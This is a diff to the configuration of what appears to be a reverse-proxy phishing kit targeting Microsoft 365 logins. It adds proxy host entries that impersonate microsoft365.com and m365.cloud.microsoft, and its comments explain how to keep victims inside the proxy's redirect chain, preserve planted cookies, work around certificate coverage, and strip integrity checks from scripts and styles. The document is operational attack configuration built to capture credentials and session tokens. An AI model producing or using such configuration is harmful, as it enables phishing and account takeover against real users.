@@ -173,6 +173,31 @@ proxy_hosts:
       rewrite_js: true
       rewrite_css: true
 
+  # The portal redirect chain (verified): portal.<base>/?wa=wsignin1.0 302s to
+  # www.microsoft365.com, which 302s to m365.cloud.microsoft/login, which 302s to
+  # the authorize endpoint. Undeclared, the first hop leaves the proxy onto the
+  # real host and the victim's planted cookies are never sent.
+  - phish_sub: ms365
+    orig_sub: www
+    domain: microsoft365.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # Without this entry the suffix rule maps m365.cloud.microsoft onto
+  # `m365.cloud.<base>` - a four-label name that no wildcard cert covers - so
+  # declare it to land on a one-label phish host instead.
+  - phish_sub: m365
+    orig_sub: m365
+    domain: cloud.microsoft
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
 # Substring/regex matched against the request URL to decide "this is the login
 # step". M365 uses several: the interactive page, the SAS POST, and the
 # OAuth2 authorize endpoint when a relying party kicks the flow off.
